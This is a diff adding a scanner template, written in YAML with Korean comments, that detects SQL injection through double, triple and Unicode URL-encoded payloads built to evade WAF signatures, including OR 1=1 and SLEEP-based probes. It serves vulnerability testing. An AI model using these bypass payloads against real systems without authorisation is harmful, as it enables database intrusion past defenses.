@@ -1,0 +1,35 @@
+id: sqli-double-encoding-bypass
+
+info:
+  name: 'SQL Injection — Double URL Encoding WAF Bypass'
+  severity: 'high'
+  description: |
+    이중 URL 인코딩으로 WAF 시그니처를 우회하는 SQLi 탐지.
+    %27 → %2527, 공백 → %2520 형태로 인코딩을 중첩 적용.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "1%2527"                              # 이중 인코딩 '
+  - "1%2527%20OR%25201%253D1--"          # ' OR 1=1-- 이중 인코딩
+  - "%2527%20OR%20%25271%2527%253D%25271" # ' OR '1'='1 이중 인코딩
+  - "1%27%20AND%20SLEEP(5)--"            # 단순 인코딩 + SLEEP
+  - "1%252527"                            # 삼중 인코딩 시도
+  - "1%u0027"                             # Unicode 인코딩 우회 (IIS)
+  - "1%u0027%20OR%20%u00271%u0027%3D%u00271"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'you have an error in your sql syntax'
+      - 'warning: mysql'
+      - 'ora-'
+      - 'unclosed quotation mark'
+      - 'syntax error'
+
+  - type: time
+    delay: 5
